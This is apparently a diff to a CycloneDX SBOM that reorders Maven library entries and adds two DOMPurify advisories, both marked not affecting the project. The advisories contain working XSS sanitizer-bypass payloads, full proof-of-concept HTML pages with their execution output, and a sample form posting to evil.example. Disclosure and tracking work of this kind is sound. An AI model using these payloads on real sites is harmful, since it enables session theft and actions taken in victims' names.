@@ -1,10 +1,10 @@
 {
   "bomFormat": "CycloneDX",
   "specVersion": "1.5",
-  "serialNumber": "urn:uuid:e4a9ef28-eada-48f1-8739-26461879f6b5",
+  "serialNumber": "urn:uuid:0422a435-b716-4135-a456-f62e74ba951c",
   "version": 1,
   "metadata": {
-    "timestamp": "2026-12-03T16:56:52Z",
+    "timestamp": "2026-12-04T08:52:38Z",
     "tools": {
       "components": [
         {
@@ -101,57 +101,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "103a731d-fc1b-45c0-acb6-d34ce228c96c",
-      "group": "org.apache.xmlgraphics",
-      "name": "batik-bridge",
-      "version": "1.17",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "500b1cd69e73cbd90a98d46477fecc0d"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "d8246a26d8e0503fc30822fed2a8595b3659af90"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "3bd027e19a0be2496c2c3950152525c91461a7d081edbd828bb3d2d269ec5870"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "15904f806a9ed8e36d52344d1d5e62f3b345dddb50390600951f1442cb5481f76a1301a3e9b2707e817317ad44400921"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "b218e2b7a14e0a8275a72705956b25788dd0191c4c951e730b7e750652305e6d592d0eb4f9e34c435f553f471458a03c935981abef01bc36d0c0172ebd1a6f12"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "bdab6966e07278f5d728708a773dc04fd14d36a701ad929e1f833ab3da285c62"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "1a934c7b78b3f472f1fad663628bcc57fc2a410e6285e4d711c0d9090600693cdc892b4964cd9dd0e4d04c227a9d318a95c3d01e78c1679a1d0292f3fb085d83"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "88944d5a82fb1bbe50c0cf7716f186131849a60e47912e03c62ca8339a79a85c5f25b25c65af17d572daf918e730f5ea"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.apache.xmlgraphics/batik-bridge@1.17"
-    },
-    {
-      "type": "library",
       "bom-ref": "e553cd8a-aa7a-478f-8f1f-06a124f8ea56",
       "group": "org.apache.xmlgraphics",
       "name": "batik-bridge",
@@ -214,6 +163,57 @@
           "url": "scm:svn:https://svn.apache.org/repos/asf/xmlgraphics/batik/trunk/batik-bridge/"
         }
       ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "103a731d-fc1b-45c0-acb6-d34ce228c96c",
+      "group": "org.apache.xmlgraphics",
+      "name": "batik-bridge",
+      "version": "1.17",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "500b1cd69e73cbd90a98d46477fecc0d"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "d8246a26d8e0503fc30822fed2a8595b3659af90"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "3bd027e19a0be2496c2c3950152525c91461a7d081edbd828bb3d2d269ec5870"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "15904f806a9ed8e36d52344d1d5e62f3b345dddb50390600951f1442cb5481f76a1301a3e9b2707e817317ad44400921"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "b218e2b7a14e0a8275a72705956b25788dd0191c4c951e730b7e750652305e6d592d0eb4f9e34c435f553f471458a03c935981abef01bc36d0c0172ebd1a6f12"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "bdab6966e07278f5d728708a773dc04fd14d36a701ad929e1f833ab3da285c62"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "1a934c7b78b3f472f1fad663628bcc57fc2a410e6285e4d711c0d9090600693cdc892b4964cd9dd0e4d04c227a9d318a95c3d01e78c1679a1d0292f3fb085d83"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "88944d5a82fb1bbe50c0cf7716f186131849a60e47912e03c62ca8339a79a85c5f25b25c65af17d572daf918e730f5ea"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.apache.xmlgraphics/batik-bridge@1.17"
     },
     {
       "type": "library",
@@ -333,6 +333,57 @@
     },
     {
       "type": "library",
+      "bom-ref": "a3ee2421-ff33-4587-96c6-8add90b7130d",
+      "group": "org.apache.xmlgraphics",
+      "name": "batik-svggen",
+      "version": "1.17",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "d046a35fe073d3fbf26ef8422d49941b"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "2ecd4a5ab064e89172fbdd025c422e04a57a1024"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "108f725ffe135dca566d925f3ace26a5f80399f288ca190561805dec28005d63"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "60f1973c04e59003580ef772831840d15c8c8379d9911685d88467510aec7e1cd3ef01d9b7e32c4f52b2db7e96b183e3"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "84460b0cb433dcd673c0373a0d19e09bdbce9320d393a3f65e4d2b50f933579a70c8d08a959347c53e36ce7516d18ae79ab3fcde019f2d840d3b0155ddcdc585"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "0e007b13d9b5448587b02cadc33a0fafed852669f8f436f840df4f551cf124a7"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "bc4fa94ea80f79e2d550697471d90e3788da622b8c2e7f28a16c8485b44741cd4d81be8822a54ffca0535810748c96b77fcbb69be64c83d8656f16427207aba7"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "4fd6ba13aef4368a4f057cf01f34d6acaa948d01eb7832607a4b633b87a884df6b4d216023e4999de341392eb7423c7f"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "Apache-2.0",
+            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
+          }
+        }
+      ],
+      "purl": "pkg:maven/org.apache.xmlgraphics/batik-svggen@1.17"
+    },
+    {
+      "type": "library",
       "bom-ref": "ee2bd07e-859e-47b9-baf9-f8aec04a031d",
       "group": "org.apache.xmlgraphics",
       "name": "batik-svggen",
@@ -395,57 +446,6 @@
           "url": "scm:svn:https://svn.apache.org/repos/asf/xmlgraphics/batik/trunk/batik-svggen/"
         }
       ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "a3ee2421-ff33-4587-96c6-8add90b7130d",
-      "group": "org.apache.xmlgraphics",
-      "name": "batik-svggen",
-      "version": "1.17",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "d046a35fe073d3fbf26ef8422d49941b"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "2ecd4a5ab064e89172fbdd025c422e04a57a1024"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "108f725ffe135dca566d925f3ace26a5f80399f288ca190561805dec28005d63"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "60f1973c04e59003580ef772831840d15c8c8379d9911685d88467510aec7e1cd3ef01d9b7e32c4f52b2db7e96b183e3"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "84460b0cb433dcd673c0373a0d19e09bdbce9320d393a3f65e4d2b50f933579a70c8d08a959347c53e36ce7516d18ae79ab3fcde019f2d840d3b0155ddcdc585"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "0e007b13d9b5448587b02cadc33a0fafed852669f8f436f840df4f551cf124a7"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "bc4fa94ea80f79e2d550697471d90e3788da622b8c2e7f28a16c8485b44741cd4d81be8822a54ffca0535810748c96b77fcbb69be64c83d8656f16427207aba7"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "4fd6ba13aef4368a4f057cf01f34d6acaa948d01eb7832607a4b633b87a884df6b4d216023e4999de341392eb7423c7f"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "Apache-2.0",
-            "url": "http://www.apache.org/licenses/LICENSE-2.0.txt"
-          }
-        }
-      ],
-      "purl": "pkg:maven/org.apache.xmlgraphics/batik-svggen@1.17"
     },
     {
       "type": "library",
@@ -1495,57 +1495,6 @@
     },
     {
       "type": "library",
-      "bom-ref": "bb4f5a8d-12b4-48b9-867b-f966f81da346",
-      "group": "ch.qos.logback",
-      "name": "logback-classic",
-      "version": "1.6.4",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "0d8af78d22a485a930b0eedc039fbd4b"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "f244bc79f26869efa8a4efc6d40fae6b48edd4ce"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "16ccdfd1847eca169d5651c5f799ea990472350e0c38f68fd6bc47d705ef4a0a"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "7ff8f67fdf6a90902319fe4415619b230dd6399fff5e2db78d08cbd1d59f742b4aaa7d1c78cdc5d9d5926e52cbc2b5a6"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "4ea2274ac2701219db54a4447bfe22de39784ee8b8b8412b6567942a28223752086f0aefaf470b20366353d7f77df136a8b3c5565ddc2579e6bdaefddd1e7166"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "dec4db2ba36b1489ef0df8492451561167401ec7a0cdf7cf750822fda0c293d7"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "214c766495312c6a4eebd98365d9ce0c5d16c6bffed8f44ed520af5dacc4e4aaeb7844251e87110b7a1de3d08238c1206d233cc3b0d95d2003935a409b75aa49"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "e43ff8901207a457bafbc2ca08bd3a7474544dc9ebc1d8a67d6049b4b0b8aba77b758b72c853e439960bcefeabe9db25"
-        }
-      ],
-      "licenses": [
-        {
-          "license": {
-            "id": "EPL-2.0",
-            "url": "https://www.eclipse.org/legal/epl-v20.html"
-          }
-        }
-      ],
-      "purl": "pkg:maven/ch.qos.logback/logback-classic@1.6.4"
-    },
-    {
-      "type": "library",
       "bom-ref": "e47cbddc-9620-43b4-97bd-1f2d06e0e4ed",
       "group": "ch.qos.logback",
       "name": "logback-classic",
@@ -1605,6 +1554,57 @@
           "url": "https://github.com/qos-ch/logback/logback-classic"
         }
       ]
+    },
+    {
+      "type": "library",
+      "bom-ref": "bb4f5a8d-12b4-48b9-867b-f966f81da346",
+      "group": "ch.qos.logback",
+      "name": "logback-classic",
+      "version": "1.6.4",
+      "scope": "required",
+      "hashes": [
+        {
+          "alg": "MD5",
+          "content": "0d8af78d22a485a930b0eedc039fbd4b"
+        },
+        {
+          "alg": "SHA-1",
+          "content": "f244bc79f26869efa8a4efc6d40fae6b48edd4ce"
+        },
+        {
+          "alg": "SHA-256",
+          "content": "16ccdfd1847eca169d5651c5f799ea990472350e0c38f68fd6bc47d705ef4a0a"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "7ff8f67fdf6a90902319fe4415619b230dd6399fff5e2db78d08cbd1d59f742b4aaa7d1c78cdc5d9d5926e52cbc2b5a6"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "4ea2274ac2701219db54a4447bfe22de39784ee8b8b8412b6567942a28223752086f0aefaf470b20366353d7f77df136a8b3c5565ddc2579e6bdaefddd1e7166"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "dec4db2ba36b1489ef0df8492451561167401ec7a0cdf7cf750822fda0c293d7"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "214c766495312c6a4eebd98365d9ce0c5d16c6bffed8f44ed520af5dacc4e4aaeb7844251e87110b7a1de3d08238c1206d233cc3b0d95d2003935a409b75aa49"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "e43ff8901207a457bafbc2ca08bd3a7474544dc9ebc1d8a67d6049b4b0b8aba77b758b72c853e439960bcefeabe9db25"
+        }
+      ],
+      "licenses": [
+        {
+          "license": {
+            "id": "EPL-2.0",
+            "url": "https://www.eclipse.org/legal/epl-v20.html"
+          }
+        }
+      ],
+      "purl": "pkg:maven/ch.qos.logback/logback-classic@1.6.4"
     },
     {
       "type": "library",
@@ -2308,17 +2308,17 @@
       "dependsOn": []
     },
     {
-      "ref": "103a731d-fc1b-45c0-acb6-d34ce228c96c",
-      "dependsOn": [
-        "2e11dea4-fafe-474d-87f3-a87fb0ca845f",
-        "3179ab6e-aecd-4e2e-aa42-f19490683f4d"
-      ]
-    },
-    {
       "ref": "e553cd8a-aa7a-478f-8f1f-06a124f8ea56",
       "dependsOn": [
         "1618ad7d-6fab-458b-b3e2-bc7665e3416b",
         "aee42b71-27c3-4a1b-b836-9dba458b5ba5"
+      ]
+    },
+    {
+      "ref": "103a731d-fc1b-45c0-acb6-d34ce228c96c",
+      "dependsOn": [
+        "2e11dea4-fafe-474d-87f3-a87fb0ca845f",
+        "3179ab6e-aecd-4e2e-aa42-f19490683f4d"
       ]
     },
     {
@@ -2334,15 +2334,15 @@
       ]
     },
     {
-      "ref": "ee2bd07e-859e-47b9-baf9-f8aec04a031d",
-      "dependsOn": [
-        "aee42b71-27c3-4a1b-b836-9dba458b5ba5"
-      ]
-    },
-    {
       "ref": "a3ee2421-ff33-4587-96c6-8add90b7130d",
       "dependsOn": [
         "3179ab6e-aecd-4e2e-aa42-f19490683f4d"
+      ]
+    },
+    {
+      "ref": "ee2bd07e-859e-47b9-baf9-f8aec04a031d",
+      "dependsOn": [
+        "aee42b71-27c3-4a1b-b836-9dba458b5ba5"
       ]
     },
     {
@@ -2428,11 +2428,11 @@
       "dependsOn": []
     },
     {
-      "ref": "bb4f5a8d-12b4-48b9-867b-f966f81da346",
+      "ref": "e47cbddc-9620-43b4-97bd-1f2d06e0e4ed",
       "dependsOn": []
     },
     {
-      "ref": "e47cbddc-9620-43b4-97bd-1f2d06e0e4ed",
+      "ref": "bb4f5a8d-12b4-48b9-867b-f966f81da346",
       "dependsOn": []
     },
     {
@@ -5886,6 +5886,86 @@
         "state": "not_affected",
         "justification": "code_not_reachable",
         "detail": "Not applicable as this is a transitive dependency only used for internally controlled markdown rendering."
+      },
+      "affects": [
+        {
+          "ref": "df8cfb77-648c-4853-92a1-7e19b80f2503"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-hrxw-jjj6-2g2j",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 7.6,
+          "severity": "high",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:H/VA:L/SC:N/SI:N/SA:N"
+        }
+      ],
+      "cwes": [
+        79,
+        1336
+      ],
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div class=\"comment\"></div></div>\n<pre id=\"log\"></pre>\n<script>\n  const log = (m) => (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) => log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n  const wrap = (expr) => `<form><div>{</form><form>{${expr}}</form>}`;\n  log('DOMPurify ' + DOMPurify.version);\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n</script>\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual, identical in all three browsers:\n\n```\nDOMPurify 3.4.18\nvue clean: <form><div>{<form>{$emit.constructor('xss(\"vue\")')()}</form>}</div></form>\nEXECUTED: vue\nng clean : <form><div>{<form>{constructor.constructor('xss(\"ng\")')()}</form>}</div></form>\nEXECUTED: ng\n```\n\nControl, same config: `<p>{{constructor.constructor('alert(1)')()}}</p>` returns `<p> </p>`.\n\nServer-side: with DOMPurify 3.4.18 on jsdom 27.0.1, the payload returns the same string, and parsing that string yields a single text node `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the page's origin for every user who views it: session theft, actions on behalf of the victim, and content manipulation.",
+      "published": "2026-12-03T23:56:52Z",
+      "updated": "2026-12-03T23:56:53Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
+      },
+      "affects": [
+        {
+          "ref": "df8cfb77-648c-4853-92a1-7e19b80f2503"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-qm7q-q8h9-jg8q",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 6.1,
+          "severity": "medium",
+          "method": "CVSSv31",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+        },
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 5.1,
+          "severity": "medium",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N"
+        }
+      ],
+      "cwes": [
+        79,
+        1336
+      ],
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.17 returns strings that contain no `{{` or `}}`, but which turn into a live `{{…}}` expression as soon as the string is assigned to `innerHTML`. A template engine that then compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option, and the application uses it for its documented purpose. There are two independent variants.\n\nBoth variants reproduce on Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case and the \"expression split by a removed element\" case are still correctly scrubbed, so this is a gap in the existing protection, not a missing feature.\n\n### Details\n\n`SAFE_FOR_TEMPLATES` scrubbing happens in two places, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (`src/purify.ts`, around line 2396):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. On the final serialized string (`src/purify.ts`, around line 3273):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES) {\n     serializedHTML = _stripTemplateExpressions(serializedHTML);\n   }\n   ```\n\nBoth use the expressions in `src/regexp.ts`, e.g. `MUSTACHE_EXPR = /{{[\\w\\W]*|^[\\w\\W]*}}/g`.\n\n### Variant 1: nested `<form>` collapses on reparse\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nOn the first parse, `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The DOM has three separate text nodes: `{`, `{…}` and `}`. None of them contains `{{` or `}}`, so the per-node scrub does nothing.\n\nSerialized output:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string has no `{{` or `}}` either (a `<form>` tag sits between the braces), so the final string scrub also passes.\n\nWhen the consumer assigns this to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three text fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\n### Variant 2: the final string scrub cuts through markup\n\nInput:\n\n```html\n<b><i>}<x></x>}{</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nAfter the disallowed `<x>` is removed, the serialized string is `<b><i>}}{</i>{…}</b>}`. The `^[\\w\\W]*}}` branch of `MUSTACHE_EXPR` then deletes everything from the start of the string through `}}`, which removes the `<b><i>` start tags but leaves their end tags.\n\nOutput:\n\n```html\n {</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nOn reparse the orphaned `</i>` and `</b>` are dropped, and the text merges into ` {{constructor.constructor('alert(1)')()}}`.\n\nThe same regex-over-markup behaviour can also cut closing tags from the end of the output (the `{{[\\w\\W]*` branch). For example `<form action=\"https://evil.example/collect\"><input name=q>{<x></x>{</form><p>after</p>` returns `<form action=\"https://evil.example/collect\"><input name=\"q\"> ` with no `</form>`.\n\n### Root cause and suggested direction\n\nThe scrub treats \"no expression in any text node\" and \"no expression in the serialized string\" as sufficient, but the guarantee users need is \"no expression in any text node after the output is parsed again\". Possible fixes:\n\n- After serialization, reparse the output and re-run the text-node scrub until the result is stable, or scrub on a reparsed copy before returning.\n- Do not run the template regexes over serialized markup; apply them only to text nodes and attribute values, so tags are never sliced.\n- Treat lone `{` / `}` at text-node boundaries as unsafe when the adjacent sibling's text starts or ends with a brace.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.17 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nSave as `poc.html` and open it in a browser. Use `poc.html?v=2` for the second variant.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.17/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div class=\"comment\"></div></div>\n<pre id=\"log\"></pre>\n<script>\n  const log = (m) => (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) => log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n\n  // 1 = nested form, 2 = orphaned end tags\n  const variant = new URLSearchParams(location.search).get('v') === '2' ? 2 : 1;\n  const wrap = (expr) => variant === 1\n    ? `<form><div>{</form><form>{${expr}}</form>}`\n    : `<b><i>}<x></x>}{</i>{${expr}}</b>}`;\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n</script>\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual (variant 1):\n\n```\nvue clean: <form><div>{<form>{$emit.constructor('xss(\"vue\")')()}</form>}</div></form>\nEXECUTED: vue\nng clean : <form><div>{<form>{constructor.constructor('xss(\"ng\")')()}</form>}</div></form>\nEXECUTED: ng\n```\n\nActual (variant 2):\n\n```\nvue clean:  {</i>{$emit.constructor('xss(\"vue\")')()}</b>}\nEXECUTED: vue\nng clean :  {</i>{constructor.constructor('xss(\"ng\")')()}</b>}\nEXECUTED: ng\n```\n\nControls that are still scrubbed correctly with the same config:\n\n- `<p>{{constructor.constructor('alert(1)')()}}</p>` returns `<p> </p>`\n- `<div>{<foo></foo>{constructor.constructor('alert(1)')()}<foo></foo>}</div>` returns ` </div>`\n\nServer-side: with DOMPurify 3.4.17 on jsdom 27.0.1, both payloads return the same strings, and parsing those strings yields a single text node containing `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template injection.\n\nAffected: applications that sanitize untrusted HTML with `SAFE_FOR_TEMPLATES: true`, place the result in the DOM through an HTML sink such as `innerHTML`, and then have a template engine compile that DOM. Verified with Vue 3 in-DOM templates and AngularJS 1.x; other mustache-style engines that compile existing DOM are likely affected in the same way.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the origin of the page for every user who views it, with the usual consequences: session theft, actions on behalf of the victim, and content manipulation.",
+      "published": "2026-12-03T18:07:54Z",
+      "updated": "2026-12-03T18:07:56Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
       },
       "affects": [
         {
